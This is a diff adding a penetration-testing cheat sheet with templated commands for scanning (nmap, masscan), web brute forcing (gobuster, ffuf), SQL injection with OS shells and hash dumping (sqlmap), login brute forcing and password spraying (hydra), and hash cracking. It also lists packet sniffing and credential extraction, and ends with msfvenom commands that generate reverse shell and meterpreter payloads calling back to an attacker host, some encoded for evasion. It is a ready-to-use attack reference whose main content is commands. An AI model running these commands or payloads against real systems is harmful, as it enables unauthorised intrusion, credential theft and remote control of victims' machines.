@@ -1,0 +1,2625 @@
+% nmap, scan, network, recon, ports
+
+# Quick scan top 1000 ports
+nmap <target>
+
+# Scan specific ports
+nmap -p <ports> <target>
+
+# Scan all 65535 ports
+nmap -p- <target>
+
+# Fast scan (top 100 ports)
+nmap -F <target>
+
+# Service version detection
+nmap -sV <target>
+
+# OS detection
+nmap -O <target>
+
+# Aggressive scan (OS + version + scripts + traceroute)
+nmap -A <target>
+
+# Stealth SYN scan
+sudo nmap -sS <target>
+
+# TCP connect scan (no root needed)
+nmap -sT <target>
+
+# UDP scan
+sudo nmap -sU <target>
+
+# Combined TCP SYN + UDP scan
+sudo nmap -sS -sU <target>
+
+# Scan with default NSE scripts
+nmap -sC <target>
+
+# Full recon scan (version + scripts + OS)
+sudo nmap -sS -sV -sC -O -p- <target>
+
+# Scan with specific NSE script
+nmap --script <nse_script> <target>
+
+# Scan with script category
+nmap --script <script_category> <target>
+
+# List available NSE scripts
+ls /usr/share/nmap/scripts/ | grep '<search_term>'
+
+# Search NSE scripts by keyword
+nmap --script-help "*<search_term>*"
+
+# Scan for vulnerabilities with NSE
+nmap --script vuln <target>
+
+# Scan for SMB vulnerabilities
+nmap --script smb-vuln* -p 445 <target>
+
+# Scan subnet (ping sweep)
+nmap -sn <subnet>
+
+# Scan subnet — list alive hosts only
+nmap -sn <subnet> | grep "Nmap scan report"
+
+# Skip host discovery (scan even if ping blocked)
+nmap -Pn <target>
+
+# Scan with timing template (0=paranoid, 5=insane)
+nmap -T<timing> <target>
+
+# Scan with decoys (evade IDS)
+sudo nmap -D RND:10 <target>
+
+# Scan through a proxy (SOCKS4/5)
+nmap --proxies socks4://<proxy_host>:<proxy_port> <target>
+
+# Fragment packets (evade firewalls)
+sudo nmap -f <target>
+
+# Spoof source port
+sudo nmap --source-port <source_port> <target>
+
+# Idle/zombie scan
+sudo nmap -sI <zombie_host> <target>
+
+# Scan and save output in all formats
+nmap -oA <output_name> <target>
+
+# Save output as XML
+nmap -oX <output_name>.xml <target>
+
+# Save output as grepable
+nmap -oG <output_name>.gnmap <target>
+
+# Scan with verbose output
+nmap -v <target>
+
+# Scan for specific service on subnet
+nmap -p <ports> --open <subnet>
+
+# Scan — show only open ports
+nmap --open <target>
+
+# Scan IPv6 target
+nmap -6 <target>
+
+# ARP scan local network (fast host discovery)
+sudo nmap -PR -sn <subnet>
+
+# FTP bounce scan
+nmap -b <ftp_host> <target>
+
+# Scan with custom MAC address
+sudo nmap --spoof-mac <mac_address> <target>
+
+# Detect firewall/IDS rules
+nmap -sA <target>
+
+# Scan for heartbleed
+nmap --script ssl-heartbleed -p 443 <target>
+
+# Enumerate HTTP methods
+nmap --script http-methods -p 80,443 <target>
+
+# Brute force DNS subdomains
+nmap --script dns-brute <domain>
+
+$ target: echo "" --- --header "Target IP/hostname"
+$ subnet: echo -e "192.168.1.0/24\n10.0.0.0/24\n172.16.0.0/24" --- --header "Subnet CIDR"
+$ ports: echo -e "80,443\n22,80,443,8080\n21,22,25,80,443,3306,8080\n1-1024" --- --header "Ports"
+$ nse_script: ls /usr/share/nmap/scripts/ 2>/dev/null | sed 's/.nse$//' | head -50 --- --header "NSE Script"
+$ script_category: echo -e "vuln\nauth\nbrute\ndefault\ndiscovery\nexploit\nexternal\nfuzzer\nintrusive\nmalware\nsafe\nversion" --- --header "Script Category"
+$ timing: echo -e "0\n1\n2\n3\n4\n5" --- --header "Timing (0=paranoid, 5=insane)"
+$ source_port: echo -e "53\n80\n443\n88" --- --header "Source Port"
+
+% masscan, scan, fast, network
+
+# Fast scan all ports on target
+sudo masscan <target> -p0-65535 --rate=<scan_rate>
+
+# Scan specific ports on subnet
+sudo masscan <subnet> -p <ports> --rate=<scan_rate>
+
+# Scan top web ports on subnet
+sudo masscan <subnet> -p 80,443,8080,8443 --rate=<scan_rate>
+
+# Scan with banner grabbing
+sudo masscan <target> -p <ports> --banners --rate=<scan_rate>
+
+# Scan and output to file
+sudo masscan <target> -p <ports> --rate=<scan_rate> -oG <output_name>.gnmap
+
+# Scan and output as JSON
+sudo masscan <target> -p <ports> --rate=<scan_rate> -oJ <output_name>.json
+
+# Scan and output as XML
+sudo masscan <target> -p <ports> --rate=<scan_rate> -oX <output_name>.xml
+
+# Resume interrupted scan
+sudo masscan --resume paused.conf
+
+# Scan excluding hosts
+sudo masscan <subnet> -p <ports> --excludefile <exclude_file> --rate=<scan_rate>
+
+$ scan_rate: echo -e "1000\n5000\n10000\n50000\n100000" --- --header "Packets/sec"
+
+% rustscan, scan, fast, ports
+
+# Fast scan with rustscan then nmap
+rustscan -a <target> -- -sV -sC
+
+# Scan specific ports
+rustscan -a <target> -p <ports>
+
+# Scan with custom range
+rustscan -a <target> -r 1-65535
+
+# Scan with batch size
+rustscan -a <target> -b <batch_size>
+
+# Scan multiple targets
+rustscan -a <target1>,<target2>
+
+# Scan with timeout
+rustscan -a <target> --timeout <timeout_ms>
+
+# Scan and pass args to nmap
+rustscan -a <target> -- -A --script vuln
+
+$ batch_size: echo -e "1000\n3000\n5000\n10000" --- --header "Batch size"
+$ timeout_ms: echo -e "1500\n3000\n5000" --- --header "Timeout (ms)"
+
+% gobuster, directory, web, brute, fuzzing
+
+# Directory brute force
+gobuster dir -u <url> -w <wordlist>
+
+# Directory brute with extensions
+gobuster dir -u <url> -w <wordlist> -x <extensions>
+
+# Directory brute with threads
+gobuster dir -u <url> -w <wordlist> -t <threads>
+
+# Directory brute with status code filter
+gobuster dir -u <url> -w <wordlist> -s <status_codes>
+
+# Directory brute excluding status codes
+gobuster dir -u <url> -w <wordlist> -b <exclude_codes>
+
+# Directory brute with cookies
+gobuster dir -u <url> -w <wordlist> -c "<cookie>"
+
+# Directory brute with custom header
+gobuster dir -u <url> -w <wordlist> -H "Authorization: Bearer <token>"
+
+# Directory brute following redirects
+gobuster dir -u <url> -w <wordlist> -r
+
+# Directory brute with proxy
+gobuster dir -u <url> -w <wordlist> --proxy <proxy_url>
+
+# Directory brute ignore TLS errors
+gobuster dir -u <url> -w <wordlist> -k
+
+# DNS subdomain brute force
+gobuster dns -d <domain> -w <dns_wordlist>
+
+# DNS brute with resolver
+gobuster dns -d <domain> -w <dns_wordlist> -r <resolver>
+
+# VHOST brute force
+gobuster vhost -u <url> -w <dns_wordlist>
+
+# VHOST brute appending domain
+gobuster vhost -u <url> -w <dns_wordlist> --append-domain
+
+# Fuzzing mode
+gobuster fuzz -u <url>/FUZZ -w <wordlist>
+
+# S3 bucket enumeration
+gobuster s3 -w <wordlist>
+
+# Save output to file
+gobuster dir -u <url> -w <wordlist> -o <output_name>.txt
+
+$ url: echo "" --- --header "Target URL (http://...)"
+$ wordlist: echo -e "/usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt\n/usr/share/wordlists/dirb/common.txt\n/usr/share/wordlists/dirb/big.txt\n/usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt\n/usr/share/seclists/Discovery/Web-Content/common.txt\n/usr/share/wordlists/dirbuster/directory-list-2.3-small.txt" --- --header "Wordlist"
+$ dns_wordlist: echo -e "/usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt\n/usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt\n/usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt\n/usr/share/wordlists/amass/subdomains-top1mil-5000.txt" --- --header "DNS Wordlist"
+$ extensions: echo -e "php,html,txt\nphp,asp,aspx,jsp\nhtml,js,txt,bak,old\nphp,html,txt,bak,zip,tar.gz" --- --header "Extensions"
+$ threads: echo -e "10\n20\n50\n100" --- --header "Threads"
+$ status_codes: echo -e "200,204,301,302,307\n200,204,301,302,307,401,403" --- --header "Status Codes"
+$ exclude_codes: echo -e "404\n404,403\n404,403,500" --- --header "Exclude Codes"
+$ resolver: echo -e "8.8.8.8\n1.1.1.1\n9.9.9.9" --- --header "DNS Resolver"
+$ proxy_url: echo -e "http://127.0.0.1:8080\nsocks5://127.0.0.1:1080" --- --header "Proxy URL"
+
+% ffuf, fuzzing, web, brute, discovery
+
+# Directory fuzzing
+ffuf -u <url>/FUZZ -w <wordlist>
+
+# File extension fuzzing
+ffuf -u <url>/FUZZ -w <wordlist> -e <extensions>
+
+# Parameter fuzzing (GET)
+ffuf -u <url>?FUZZ=test -w <wordlist>
+
+# Parameter value fuzzing (GET)
+ffuf -u "<url>?<param>=FUZZ" -w <wordlist>
+
+# POST data fuzzing
+ffuf -u <url> -X POST -d "<param>=FUZZ" -w <wordlist>
+
+# Header fuzzing
+ffuf -u <url> -H "FUZZ: test" -w <wordlist>
+
+# Subdomain/VHOST fuzzing
+ffuf -u <url> -H "Host: FUZZ.<domain>" -w <dns_wordlist>
+
+# Multi-position fuzzing (clusterbomb)
+ffuf -u <url> -X POST -d "user=W1&pass=W2" -w <wordlist>:W1 -w <wordlist>:W2 -mode clusterbomb
+
+# Filter by response size
+ffuf -u <url>/FUZZ -w <wordlist> -fs <filter_size>
+
+# Filter by status code
+ffuf -u <url>/FUZZ -w <wordlist> -fc <exclude_codes>
+
+# Match only specific status codes
+ffuf -u <url>/FUZZ -w <wordlist> -mc <status_codes>
+
+# Filter by response words
+ffuf -u <url>/FUZZ -w <wordlist> -fw <filter_words>
+
+# Filter by response lines
+ffuf -u <url>/FUZZ -w <wordlist> -fl <filter_lines>
+
+# Filter by regex
+ffuf -u <url>/FUZZ -w <wordlist> -fr "<regex>"
+
+# Fuzz with cookie
+ffuf -u <url>/FUZZ -w <wordlist> -b "<cookie>"
+
+# Fuzz with auth header
+ffuf -u <url>/FUZZ -w <wordlist> -H "Authorization: Bearer <token>"
+
+# Fuzz through proxy (Burp)
+ffuf -u <url>/FUZZ -w <wordlist> -x <proxy_url>
+
+# Fuzz with rate limiting
+ffuf -u <url>/FUZZ -w <wordlist> -rate <rate_limit>
+
+# Fuzz with threads
+ffuf -u <url>/FUZZ -w <wordlist> -t <threads>
+
+# Fuzz with delay between requests
+ffuf -u <url>/FUZZ -w <wordlist> -p <delay>
+
+# Fuzz with recursion
+ffuf -u <url>/FUZZ -w <wordlist> -recursion -recursion-depth <depth>
+
+# Save output as JSON
+ffuf -u <url>/FUZZ -w <wordlist> -o <output_name>.json -of json
+
+# Save output as CSV
+ffuf -u <url>/FUZZ -w <wordlist> -o <output_name>.csv -of csv
+
+# Fuzz with auto-calibration (auto-filter)
+ffuf -u <url>/FUZZ -w <wordlist> -ac
+
+# Fuzz with custom HTTP method
+ffuf -u <url>/FUZZ -w <wordlist> -X <http_method>
+
+$ filter_size: echo "" --- --header "Response size to filter"
+$ filter_words: echo "" --- --header "Word count to filter"
+$ filter_lines: echo "" --- --header "Line count to filter"
+$ rate_limit: echo -e "10\n50\n100\n500" --- --header "Requests/sec"
+$ delay: echo -e "0.1\n0.5\n1\n2" --- --header "Delay (seconds)"
+$ depth: echo -e "1\n2\n3\n5" --- --header "Recursion Depth"
+$ http_method: echo -e "GET\nPOST\nPUT\nDELETE\nPATCH\nOPTIONS" --- --header "HTTP Method"
+$ param: echo "" --- --header "Parameter name"
+
+% nikto, web, vulnerability, scanner
+
+# Basic web vulnerability scan
+nikto -h <url>
+
+# Scan specific port
+nikto -h <target> -p <ports>
+
+# Scan with SSL
+nikto -h <url> -ssl
+
+# Scan with authentication
+nikto -h <url> -id "<username>:<password>"
+
+# Scan with proxy
+nikto -h <url> -useproxy <proxy_url>
+
+# Scan specific tuning options
+nikto -h <url> -Tuning <tuning>
+
+# Save output to file
+nikto -h <url> -o <output_name>.html -Format htm
+
+# Save output as CSV
+nikto -h <url> -o <output_name>.csv -Format csv
+
+# Scan with evasion techniques
+nikto -h <url> -evasion <evasion>
+
+# Scan and follow redirects
+nikto -h <url> -followredirects
+
+# Scan with custom user agent
+nikto -h <url> -useragent "<user_agent>"
+
+# Update nikto database
+nikto -update
+
+# List available plugins
+nikto -list-plugins
+
+$ tuning: echo -e "1\n2\n3\n4\n5\n6\n7\n8\n9\n0\na\nb\nc\nx" --- --header "1=files,2=misconfig,3=info,4=XSS,5=SQLi,6=RFI,9=SQLi,0=file upload,x=all"
+$ evasion: echo -e "1\n2\n3\n4\n5\n6\n7\n8" --- --header "1=random URI,2=self-ref,3=premature end,4=long URL,5=fake param,6=TAB,7=case,8=Win dir sep"
+$ user_agent: echo -e "Mozilla/5.0 (Windows NT 10.0; Win64; x64)\nGooglebot/2.1\ncurl/7.68.0" --- --header "User Agent"
+
+% sqlmap, sql, injection, database, exploit
+
+# Basic SQL injection test
+sqlmap -u "<url_with_param>"
+
+# Test specific parameter
+sqlmap -u "<url_with_param>" -p <param>
+
+# Test POST request
+sqlmap -u <url> --data "<post_data>"
+
+# Test with cookie
+sqlmap -u "<url_with_param>" --cookie "<cookie>"
+
+# Test with custom headers
+sqlmap -u "<url_with_param>" -H "Authorization: Bearer <token>"
+
+# Auto-detect and exploit
+sqlmap -u "<url_with_param>" --batch
+
+# Enumerate databases
+sqlmap -u "<url_with_param>" --dbs
+
+# Enumerate tables in database
+sqlmap -u "<url_with_param>" -D <database> --tables
+
+# Dump table columns
+sqlmap -u "<url_with_param>" -D <database> -T <table> --columns
+
+# Dump table data
+sqlmap -u "<url_with_param>" -D <database> -T <table> --dump
+
+# Dump specific columns
+sqlmap -u "<url_with_param>" -D <database> -T <table> -C "<columns>" --dump
+
+# Dump all databases
+sqlmap -u "<url_with_param>" --dump-all
+
+# Get current user
+sqlmap -u "<url_with_param>" --current-user
+
+# Get current database
+sqlmap -u "<url_with_param>" --current-db
+
+# Check if DBA
+sqlmap -u "<url_with_param>" --is-dba
+
+# List database users
+sqlmap -u "<url_with_param>" --users
+
+# Dump password hashes
+sqlmap -u "<url_with_param>" --passwords
+
+# OS shell (if possible)
+sqlmap -u "<url_with_param>" --os-shell
+
+# SQL shell
+sqlmap -u "<url_with_param>" --sql-shell
+
+# Read file from server
+sqlmap -u "<url_with_param>" --file-read="<remote_file>"
+
+# Write file to server
+sqlmap -u "<url_with_param>" --file-write="<local_file>" --file-dest="<remote_file>"
+
+# Test with specific technique
+sqlmap -u "<url_with_param>" --technique=<sqli_technique>
+
+# Test with specific DBMS
+sqlmap -u "<url_with_param>" --dbms=<dbms>
+
+# Set injection level and risk
+sqlmap -u "<url_with_param>" --level=<level> --risk=<risk>
+
+# Use tamper scripts
+sqlmap -u "<url_with_param>" --tamper=<tamper_script>
+
+# Test from Burp request file
+sqlmap -r <request_file>
+
+# Test with random user agent
+sqlmap -u "<url_with_param>" --random-agent
+
+# Test through proxy
+sqlmap -u "<url_with_param>" --proxy=<proxy_url>
+
+# Crawl and test
+sqlmap -u <url> --crawl=<depth>
+
+# Multi-threaded
+sqlmap -u "<url_with_param>" --threads=<threads>
+
+# Enumerate privileges
+sqlmap -u "<url_with_param>" --privileges
+
+# WAF bypass with tamper
+sqlmap -u "<url_with_param>" --tamper=space2comment,between,randomcase
+
+# List tamper scripts
+sqlmap --list-tampers
+
+$ url_with_param: echo "" --- --header "URL with parameter (e.g. http://site.com/page?id=1)"
+$ post_data: echo "" --- --header "POST data (e.g. user=admin&pass=test)"
+$ database: echo "" --- --header "Database name"
+$ table: echo "" --- --header "Table name"
+$ columns: echo "" --- --header "Column names (comma separated)"
+$ sqli_technique: echo -e "B\nE\nU\nS\nT\nQ\nBEUST" --- --header "B=boolean,E=error,U=union,S=stacked,T=time,Q=inline"
+$ dbms: echo -e "mysql\npostgresql\nmssql\noracle\nsqlite\naccess" --- --header "DBMS"
+$ level: echo -e "1\n2\n3\n4\n5" --- --header "Level (1-5, higher=more tests)"
+$ risk: echo -e "1\n2\n3" --- --header "Risk (1-3, higher=more dangerous)"
+$ tamper_script: echo -e "space2comment\nbetween\nrandomcase\nbase64encode\ncharencode\nhexencode\nspace2plus\nunionalltounion" --- --header "Tamper Script"
+$ request_file: find . -name "*.req" -o -name "*.txt" 2>/dev/null | head -20 --- --header "Request File"
+$ remote_file: echo -e "/etc/passwd\n/etc/shadow\n/var/www/html/config.php" --- --header "Remote File Path"
+$ local_file: echo "" --- --header "Local File Path"
+
+% hydra, brute, password, login, crack
+
+# Brute force SSH
+hydra -l <username> -P <password_list> <target> ssh
+
+# Brute force SSH with user list
+hydra -L <user_list> -P <password_list> <target> ssh
+
+# Brute force FTP
+hydra -l <username> -P <password_list> <target> ftp
+
+# Brute force HTTP POST form
+hydra -l <username> -P <password_list> <target> http-post-form "<login_path>:<post_body>:<fail_string>"
+
+# Brute force HTTP GET basic auth
+hydra -l <username> -P <password_list> <target> http-get <login_path>
+
+# Brute force RDP
+hydra -l <username> -P <password_list> <target> rdp
+
+# Brute force MySQL
+hydra -l <username> -P <password_list> <target> mysql
+
+# Brute force PostgreSQL
+hydra -l <username> -P <password_list> <target> postgres
+
+# Brute force SMB
+hydra -l <username> -P <password_list> <target> smb
+
+# Brute force SMTP
+hydra -l <username> -P <password_list> <target> smtp
+
+# Brute force POP3
+hydra -l <username> -P <password_list> <target> pop3
+
+# Brute force IMAP
+hydra -l <username> -P <password_list> <target> imap
+
+# Brute force Telnet
+hydra -l <username> -P <password_list> <target> telnet
+
+# Brute force VNC
+hydra -P <password_list> <target> vnc
+
+# Brute force SNMP
+hydra -P <password_list> <target> snmp
+
+# Brute force with specific port
+hydra -l <username> -P <password_list> -s <port> <target> <service>
+
+# Brute force with threads
+hydra -l <username> -P <password_list> -t <threads> <target> <service>
+
+# Brute force with wait time
+hydra -l <username> -P <password_list> -W <wait_time> <target> <service>
+
+# Brute force — try password as login
+hydra -l <username> -P <password_list> -e nsr <target> <service>
+
+# Brute force — try null, same, reversed passwords
+hydra -L <user_list> -P <password_list> -e nsr <target> <service>
+
+# Spray single password across users
+hydra -L <user_list> -p '<single_password>' <target> <service>
+
+# Resume interrupted attack
+hydra -R
+
+# Save output to file
+hydra -l <username> -P <password_list> -o <output_name>.txt <target> <service>
+
+# Verbose mode
+hydra -l <username> -P <password_list> -V <target> <service>
+
+# Show all supported protocols
+hydra -h | grep "Supported services"
+
+$ username: echo -e "admin\nroot\nuser\ntest\nadministrator" --- --header "Username"
+$ user_list: echo -e "/usr/share/seclists/Usernames/top-usernames-shortlist.txt\n/usr/share/seclists/Usernames/Names/names.txt\n/usr/share/wordlists/metasploit/unix_users.txt" --- --header "User List"
+$ password_list: echo -e "/usr/share/wordlists/rockyou.txt\n/usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-1000.txt\n/usr/share/seclists/Passwords/Common-Credentials/best1050.txt\n/usr/share/seclists/Passwords/darkweb2017-top10000.txt\n/usr/share/wordlists/fasttrack.txt" --- --header "Password List"
+$ service: echo -e "ssh\nftp\nhttp-post-form\nhttp-get\nrdp\nmysql\npostgres\nsmb\nsnmp\ntelnet\nvnc\nimap\npop3\nsmtp" --- --header "Service"
+$ login_path: echo "" --- --header "Login path (e.g. /login.php)"
+$ post_body: echo "" --- --header "POST body (e.g. user=^USER^&pass=^PASS^)"
+$ fail_string: echo "" --- --header "Failure string (e.g. Invalid password)"
+$ wait_time: echo -e "1\n2\n5\n10" --- --header "Wait (seconds)"
+$ single_password: echo "" --- --header "Single password to spray"
+$ port: echo "" --- --header "Port number"
+
+% john, password, crack, hash
+
+# Crack password hash (auto-detect format)
+john <hash_file>
+
+# Crack with wordlist
+john --wordlist=<password_list> <hash_file>
+
+# Crack with specific format
+john --format=<hash_format> <hash_file>
+
+# Crack with rules (mangling)
+john --wordlist=<password_list> --rules <hash_file>
+
+# Crack with specific rules
+john --wordlist=<password_list> --rules=<rule_set> <hash_file>
+
+# Show cracked passwords
+john --show <hash_file>
+
+# Show cracked passwords for specific format
+john --show --format=<hash_format> <hash_file>
+
+# Resume interrupted cracking
+john --restore
+
+# Incremental (brute force) mode
+john --incremental <hash_file>
+
+# Incremental with specific charset
+john --incremental=<charset> <hash_file>
+
+# Single crack mode (uses username info)
+john --single <hash_file>
+
+# External mode / mask attack
+john --mask='?l?l?l?l?d?d?d?d' <hash_file>
+
+# List supported formats
+john --list=formats
+
+# List supported formats (grep)
+john --list=formats | tr ',' '\n' | grep -i '<search_term>'
+
+# List available rules
+john --list=rules
+
+# Generate hash for testing
+echo -n "<plaintext>" | md5sum
+
+# Convert /etc/shadow for john
+sudo unshadow /etc/passwd /etc/shadow > <hash_file>
+
+# Extract hash from zip file
+zip2john <zip_archive> > <hash_file>
+
+# Extract hash from rar file
+rar2john <rar_file> > <hash_file>
+
+# Extract hash from 7z file
+7z2john <seven_z_archive> > <hash_file>
+
+# Extract hash from PDF
+pdf2john <pdf_file> > <hash_file>
+
+# Extract hash from SSH key
+ssh2john <ssh_key> > <hash_file>
+
+# Extract hash from KeePass database
+keepass2john <keepass_db> > <hash_file>
+
+# Extract hash from Office document
+office2john <office_file> > <hash_file>
+
+# Extract hash from BitLocker
+bitlocker2john <image_file> > <hash_file>
+
+# Benchmark john performance
+john --test
+
+$ hash_file: find . -name "*.hash" -o -name "*.txt" 2>/dev/null | head -20 --- --header "Hash File"
+$ hash_format: echo -e "raw-md5\nraw-sha1\nraw-sha256\nraw-sha512\nbcrypt\nNT\nLM\nsha512crypt\nsha256crypt\nmd5crypt\nwpa\nkrb5tgs\nkrb5asrep\nmssql\nmysql-sha1\nPKZIP\nRAR5\n7z" --- --header "Hash Format"
+$ rule_set: echo -e "best64\nJumbo\nKoreLogic\nd3ad0ne\ndive\nInsidePro\nAll" --- --header "Rule Set"
+$ charset: echo -e "Alnum\nAlpha\nDigits\nLatin1\nLowerNum\nUpperNum\nLower\nUpper" --- --header "Charset"
+$ plaintext: echo "" --- --header "Plaintext to hash"
+
+% hashcat, password, crack, gpu, hash
+
+# Crack hash with wordlist
+hashcat -m <hashcat_mode> <hash_file> <password_list>
+
+# Crack with rules
+hashcat -m <hashcat_mode> <hash_file> <password_list> -r <hashcat_rules>
+
+# Crack with brute force mask
+hashcat -m <hashcat_mode> -a 3 <hash_file> '<mask>'
+
+# Crack with combinator attack
+hashcat -m <hashcat_mode> -a 1 <hash_file> <wordlist1> <wordlist2>
+
+# Crack with hybrid (wordlist + mask)
+hashcat -m <hashcat_mode> -a 6 <hash_file> <password_list> '?d?d?d'
+
+# Crack with hybrid (mask + wordlist)
+hashcat -m <hashcat_mode> -a 7 <hash_file> '?d?d?d' <password_list>
+
+# Show cracked results
+hashcat -m <hashcat_mode> <hash_file> --show
+
+# Resume session
+hashcat --restore
+
+# Benchmark all hash modes
+hashcat -b
+
+# Benchmark specific mode
+hashcat -b -m <hashcat_mode>
+
+# Show progress/status
+hashcat -m <hashcat_mode> <hash_file> <password_list> --status --status-timer=10
+
+# Use specific device (GPU)
+hashcat -m <hashcat_mode> <hash_file> <password_list> -d <device_id>
+
+# Force CPU if no GPU
+hashcat -m <hashcat_mode> <hash_file> <password_list> -D 1
+
+# Set workload profile
+hashcat -m <hashcat_mode> <hash_file> <password_list> -w <workload>
+
+# Output cracked to file
+hashcat -m <hashcat_mode> <hash_file> <password_list> -o <output_name>.txt
+
+# List example hashes for a mode
+hashcat -m <hashcat_mode> --example-hashes
+
+# Crack NTLM hash
+hashcat -m 1000 <hash_file> <password_list>
+
+# Crack WPA/WPA2 handshake
+hashcat -m 22000 <hash_file> <password_list>
+
+# Crack bcrypt
+hashcat -m 3200 <hash_file> <password_list>
+
+# Crack Kerberoast (TGS)
+hashcat -m 13100 <hash_file> <password_list>
+
+# Crack AS-REP roast
+hashcat -m 18200 <hash_file> <password_list>
+
+# Crack NetNTLMv2
+hashcat -m 5600 <hash_file> <password_list>
+
+$ hashcat_mode: echo -e "0\n100\n1400\n1700\n1000\n3200\n5600\n13100\n18200\n22000\n500\n1800\n7400\n11600\n13000\n17300" --- --header "0=MD5,100=SHA1,1400=SHA256,1700=SHA512,1000=NTLM,3200=bcrypt,22000=WPA"
+$ hashcat_rules: echo -e "/usr/share/hashcat/rules/best64.rule\n/usr/share/hashcat/rules/rockyou-30000.rule\n/usr/share/hashcat/rules/d3ad0ne.rule\n/usr/share/hashcat/rules/dive.rule\n/usr/share/hashcat/rules/Incisive-leetspeak.rule\n/usr/share/hashcat/rules/OneRuleToRuleThemAll.rule" --- --header "Rules File"
+$ mask: echo -e "?l?l?l?l?l?l\n?u?l?l?l?l?d?d\n?d?d?d?d?d?d\n?a?a?a?a?a?a\n?l?l?l?l?l?l?d?d?s" --- --header "Mask (?l=lower ?u=upper ?d=digit ?s=special ?a=all)"
+$ workload: echo -e "1\n2\n3\n4" --- --header "1=low,2=default,3=high,4=nightmare"
+$ device_id: echo -e "1\n2\n3" --- --header "Device ID"
+
+% wireshark, tcpdump, capture, sniff, network, packets
+
+# Capture on interface (tcpdump)
+sudo tcpdump -i <interface>
+
+# Capture with verbose and ASCII
+sudo tcpdump -i <interface> -vvA
+
+# Capture specific host traffic
+sudo tcpdump -i <interface> host <target>
+
+# Capture specific port traffic
+sudo tcpdump -i <interface> port <port>
+
+# Capture specific protocol
+sudo tcpdump -i <interface> <protocol>
+
+# Capture and save to pcap
+sudo tcpdump -i <interface> -w <output_name>.pcap
+
+# Capture N packets
+sudo tcpdump -i <interface> -c <packet_count>
+
+# Capture with no DNS resolution
+sudo tcpdump -i <interface> -nn
+
+# Capture HTTP traffic
+sudo tcpdump -i <interface> -A -s0 'tcp port 80'
+
+# Capture HTTPS traffic (metadata only)
+sudo tcpdump -i <interface> 'tcp port 443'
+
+# Capture DNS queries
+sudo tcpdump -i <interface> -nn 'port 53'
+
+# Capture SYN packets only
+sudo tcpdump -i <interface> 'tcp[tcpflags] & (tcp-syn) != 0'
+
+# Capture SYN-ACK (new connections)
+sudo tcpdump -i <interface> 'tcp[tcpflags] = tcp-syn|tcp-ack'
+
+# Capture RST packets
+sudo tcpdump -i <interface> 'tcp[tcpflags] & (tcp-rst) != 0'
+
+# Capture from specific subnet
+sudo tcpdump -i <interface> net <subnet>
+
+# Capture between two hosts
+sudo tcpdump -i <interface> 'host <target> and host <target2>'
+
+# Capture excluding SSH (avoid noise)
+sudo tcpdump -i <interface> 'not port 22'
+
+# Read pcap file
+tcpdump -r <pcap_file>
+
+# Read pcap with filter
+tcpdump -r <pcap_file> 'host <target>'
+
+# Read pcap and extract ASCII
+tcpdump -r <pcap_file> -A
+
+# Open pcap in Wireshark
+wireshark <pcap_file> &
+
+# Capture with Wireshark (GUI)
+wireshark &
+
+# Capture with tshark (CLI Wireshark)
+sudo tshark -i <interface>
+
+# tshark: capture and save
+sudo tshark -i <interface> -w <output_name>.pcap
+
+# tshark: read and filter pcap
+tshark -r <pcap_file> -Y '<display_filter>'
+
+# tshark: extract specific fields
+tshark -r <pcap_file> -T fields -e ip.src -e ip.dst -e tcp.dstport
+
+# tshark: show HTTP requests
+tshark -r <pcap_file> -Y 'http.request' -T fields -e http.host -e http.request.uri
+
+# tshark: extract credentials
+tshark -r <pcap_file> -Y 'http.request.method == POST' -T fields -e http.file_data
+
+# tshark: show DNS queries
+tshark -r <pcap_file> -Y 'dns.qry.name' -T fields -e dns.qry.name
+
+# tshark: follow TCP stream
+tshark -r <pcap_file> -z follow,tcp,ascii,<stream_index>
+
+# tshark: show protocol hierarchy
+tshark -r <pcap_file> -z io,phs
+
+# tshark: conversation statistics
+tshark -r <pcap_file> -z conv,tcp
+
+# List interfaces
+tcpdump -D
+
+$ interface: ip link show | grep '^[0-9]' | awk -F': ' '{print $2}' --- --header "Interface"
+$ protocol: echo -e "tcp\nudp\nicmp\narp\nip6" --- --header "Protocol"
+$ packet_count: echo -e "100\n500\n1000\n5000" --- --header "Packet Count"
+$ pcap_file: find . -name "*.pcap" -o -name "*.pcapng" -o -name "*.cap" 2>/dev/null | head -20 --- --header "PCAP File"
+$ display_filter: echo -e "http\ndns\ntcp.port==80\nip.addr==<target>\nhttp.request\nftp\nsmtp\ntcp.flags.syn==1" --- --header "Display Filter"
+$ stream_index: echo -e "0\n1\n2\n3\n4\n5" --- --header "Stream Index"
+
+% metasploit, msfconsole, exploit, payload
+
+# Start Metasploit console
+msfconsole
+
+# Start Metasploit (quiet, no banner)
+msfconsole -q
+
+# Initialize Metasploit database
+sudo msfdb init
+
+# Check database status
+msfconsole -q -x "db_status; exit"
+
+# Search for exploit
+msfconsole -q -x "search <search_term>; exit"
+
+# Search by CVE
+msfconsole -q -x "search cve:<cve_id>; exit"
+
+# Search by type
+msfconsole -q -x "search type:<module_type> <search_term>; exit"
+
+# Search by platform
+msfconsole -q -x "search platform:<platform> <search_term>; exit"
+
+# Run exploit in one-liner
+msfconsole -q -x "use <module>; set RHOSTS <target>; set RPORT <port>; run; exit"
+
+# Generate reverse shell payload (Linux)
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=<lhost> LPORT=<lport> -f elf -o shell.elf
+
+# Generate reverse shell payload (Windows)
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<lhost> LPORT=<lport> -f exe -o shell.exe
+
+# Generate meterpreter payload (Linux)
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<lhost> LPORT=<lport> -f elf -o meterpreter.elf
+
+# Generate meterpreter payload (Windows)
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<lhost> LPORT=<lport> -f exe -o meterpreter.exe
+
+# Generate PHP reverse shell
+msfvenom -p php/reverse_php LHOST=<lhost> LPORT=<lport> -o shell.php
+
+# Generate Python reverse shell
+msfvenom -p python/shell_reverse_tcp LHOST=<lhost> LPORT=<lport> -o shell.py
+
+# Generate WAR file payload
+msfvenom -p java/shell_reverse_tcp LHOST=<lhost> LPORT=<lport> -f war -o shell.war
+
+# Generate shellcode (C format)
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=<lhost> LPORT=<lport> -f c
+
+# Generate payload with encoder
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<lhost> LPORT=<lport> -e <encoder> -i <iterations> -f exe -o encoded.exe
+
